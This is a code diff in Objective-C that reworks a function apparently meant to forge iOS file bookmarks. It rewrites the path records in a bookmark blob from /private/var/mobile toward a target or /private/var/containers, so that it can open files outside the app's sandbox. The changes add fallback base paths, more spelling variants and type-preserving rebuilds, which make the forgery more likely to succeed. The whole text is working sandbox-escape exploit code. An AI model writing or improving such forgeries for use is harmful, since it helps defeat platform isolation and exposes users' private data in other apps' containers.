@@ -2002,19 +2002,39 @@ NSDictionary *hd_probe_forged_bookmark(NSString *target) {
     if ([NSThread isMainThread])
         return @{ @"ok": @NO, @"error": @"probe must run off the main thread" };
     if (!gConn || gConnDead) hd_connect();
-    if (!gConn) return @{ @"ok": @NO, @"error": @"not connected" };
+    // No early return when the channel is down: building the bookmark is local, so the
+    // blob can still be dumped, and each attempt then reports "no connection" itself.
 
-    NSString *base = @"/private/var/mobile";
-    if (!VerifyOpenable(base)) {
-        NSDictionary *g = HDGrantEngine(base);
-        if (![g[@"ok"] boolValue])
-            return @{ @"ok": @NO, @"stage": @"grant-base",
-                      @"error": g[@"error"] ?: @"home root not granted" };
+    // Bookmark a path the app can already open. Home root is a poor base: it is often
+    // not openable, and asking the ladder for it is what wedges the provider, so the
+    // forge would die before it ever touched the blob. Media usually still has a token
+    // from earlier browsing.
+    NSArray *bases = @[@"/private/var/mobile/Media",
+                       @"/private/var/mobile/Library",
+                       @"/private/var/mobile"];
+    NSString *base = nil;
+    for (NSString *b in bases) {
+        if (VerifyOpenable(b)) { base = b; break; }
     }
+    NSMutableArray *grantErrors = [NSMutableArray array];
+    for (NSString *b in bases) {
+        if (base) break;
+        NSDictionary *g = HDGrantEngine(b);
+        if ([g[@"ok"] boolValue]) { base = b; break; }
+        [grantErrors addObject:[NSString stringWithFormat:@"%@: %@", b,
+                                g[@"error"] ?: @"refused"]];
+    }
+    if (!base.length)
+        return @{ @"ok": @NO, @"stage": @"grant-base",
+                  @"error": grantErrors.count
+                      ? [grantErrors componentsJoinedByString:@" | "]
+                      : @"no base path openable" };
 
     NSString *bmErr = nil;
     NSData *bm = BookmarkFor(base, &bmErr);
-    if (!bm.length) return @{ @"ok": @NO, @"error": bmErr ?: @"bookmark failed" };
+    if (!bm.length)
+        return @{ @"ok": @NO, @"stage": @"bookmark-base", @"base": base,
+                  @"error": bmErr ?: @"bookmark failed" };
 
     NSMutableArray *records = [NSMutableArray array], *pathKeys = [NSMutableArray array];
     for (NSNumber *k in BMKeys(bm)) {
@@ -2024,18 +2044,49 @@ NSDictionary *hd_probe_forged_bookmark(NSString *target) {
         NSString *text = [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding];
         [records addObject:@{ @"key": k, @"type": @(type), @"len": @(rec.length),
                               @"text": text ?: @"", @"preview": TokenPreview(rec) }];
-        if (text.length && [text containsString:@"mobile"]) [pathKeys addObject:k];
+        if (text.length && ([text containsString:@"mobile"] ||
+                            [text containsString:@"Media"])) [pathKeys addObject:k];
     }
 
-    // Bookmarks store the path relative to the volume root; try both spellings.
-    NSArray *candidates = @[[canonical substringFromIndex:1], canonical];
+    NSString *relBase = [base substringFromIndex:1];
+    NSString *relTarget = [canonical substringFromIndex:1];
+    NSMutableDictionary *recordType = [NSMutableDictionary dictionary];
+    NSMutableDictionary *recordText = [NSMutableDictionary dictionary];
+    for (NSNumber *k in pathKeys) {
+        uint32_t rt = 0;
+        NSData *rec = BMRecordFor(bm, k.unsignedIntValue, &rt);
+        if (!rec) continue;
+        recordType[k] = @(rt);
+        recordText[k] = [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] ?: @"";
+    }
+
+    // Every spelling worth trying for one record: absolute, volume-relative, the base
+    // path substituted for the target (keeps any suffix the record carries), and a bare
+    // component swap for blobs that store only the final component.
+    NSMutableArray *(^variants)(NSString *) = ^NSMutableArray *(NSString *text) {
+        NSMutableArray *v = [NSMutableArray arrayWithObjects:canonical, relTarget, @"containers", nil];
+        if (text.length && [text containsString:relBase])
+            [v addObject:[text stringByReplacingOccurrencesOfString:relBase withString:relTarget]];
+        if (text.length && [text containsString:base])
+            [v addObject:[text stringByReplacingOccurrencesOfString:base withString:canonical]];
+        if (text.length && [text containsString:@"mobile"])
+            [v addObject:[text stringByReplacingOccurrencesOfString:@"mobile" withString:@"containers"]];
+        [v removeObject:text];
+        NSMutableArray *out = [NSMutableArray array];
+        for (NSString *s in v) {
+            if (s.length && ![out containsObject:s]) [out addObject:s];
+        }
+        return out;
+    };
+
     NSMutableArray *attempts = [NSMutableArray array];
     for (NSNumber *k in pathKeys) {
-        for (NSString *cand in candidates) {
+        uint32_t type = [recordType[k] unsignedIntValue];
+        for (NSString *cand in variants(recordText[k] ?: @"")) {
             NSString *err = nil;
             NSData *forged = RebuildWithKey(bm, k.unsignedIntValue,
                                             [cand dataUsingEncoding:NSUTF8StringEncoding],
-                                            0x0101, NO, &err);
+                                            type, NO, &err);
             if (!forged) {
                 [attempts addObject:@{ @"key": k, @"candidate": cand,
                                        @"state": @"error", @"error": err ?: @"rebuild failed" }];
@@ -2046,52 +2097,34 @@ NSDictionary *hd_probe_forged_bookmark(NSString *target) {
             a[@"candidate"] = cand;
             [attempts addObject:a];
         }
-        // A path record may be a component ("mobile") or a longer string whose
-        // spelling we cannot predict; swapping just the component keeps whatever
-        // prefix the record carries and yields private/var/containers either way.
-        uint32_t rt = 0;
-        NSData *rec = BMRecordFor(bm, k.unsignedIntValue, &rt);
-        NSString *text = [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding];
-        if (text.length) {
-            NSString *swapped = [text stringByReplacingOccurrencesOfString:@"mobile"
-                                                                withString:@"containers"];
-            if (![swapped isEqualToString:text] && ![candidates containsObject:swapped]) {
-                NSString *err = nil;
-                NSData *forged = RebuildWithKey(bm, k.unsignedIntValue,
-                                                [swapped dataUsingEncoding:NSUTF8StringEncoding],
-                                                0x0101, NO, &err);
-                if (!forged) {
-                    [attempts addObject:@{ @"key": k, @"candidate": swapped,
-                                           @"state": @"error", @"error": err ?: @"rebuild failed" }];
-                } else {
-                    NSMutableDictionary *a = [AttemptBookmark(forged, canonical) mutableCopy];
-                    a[@"key"] = k;
-                    a[@"candidate"] = swapped;
-                    [attempts addObject:a];
-                }
-            }
-        }
     }
     // A bookmark can carry the path twice (volume-relative and absolute); rewriting
-    // only one of them leaves the pair inconsistent, so try all of them at once.
+    // only one of them leaves the pair inconsistent, so one pass rewrites all of them
+    // with the spelling each record appears to want.
     if (pathKeys.count > 1) {
-        for (NSString *cand in candidates) {
-            NSData *cur = bm;
-            NSString *err = nil;
-            for (NSNumber *k in pathKeys) {
-                cur = RebuildWithKey(cur, k.unsignedIntValue,
-                                     [cand dataUsingEncoding:NSUTF8StringEncoding],
-                                     0x0101, NO, &err);
-                if (!cur) break;
-            }
-            if (!cur) {
-                [attempts addObject:@{ @"key": @(-1), @"candidate": cand,
-                                       @"state": @"error", @"error": err ?: @"rebuild failed" }];
-                continue;
-            }
+        NSData *cur = bm;
+        NSString *err = nil;
+        for (NSNumber *k in pathKeys) {
+            NSString *text = recordText[k] ?: @"";
+            NSString *rep = relTarget;
+            if ([text containsString:relBase])
+                rep = [text stringByReplacingOccurrencesOfString:relBase withString:relTarget];
+            else if ([text hasPrefix:@"/"])
+                rep = canonical;
+            else if ([text isEqualToString:@"mobile"])
+                rep = @"containers";
+            cur = RebuildWithKey(cur, k.unsignedIntValue,
+                                 [rep dataUsingEncoding:NSUTF8StringEncoding],
+                                 [recordType[k] unsignedIntValue], NO, &err);
+            if (!cur) break;
+        }
+        if (!cur) {
+            [attempts addObject:@{ @"key": @(-1), @"candidate": @"all path records",
+                                   @"state": @"error", @"error": err ?: @"rebuild failed" }];
+        } else {
             NSMutableDictionary *a = [AttemptBookmark(cur, canonical) mutableCopy];
-            a[@"key"] = @(-1);   // every path record
-            a[@"candidate"] = cand;
+            a[@"key"] = @(-1);
+            a[@"candidate"] = @"all path records";
             [attempts addObject:a];
         }
     }
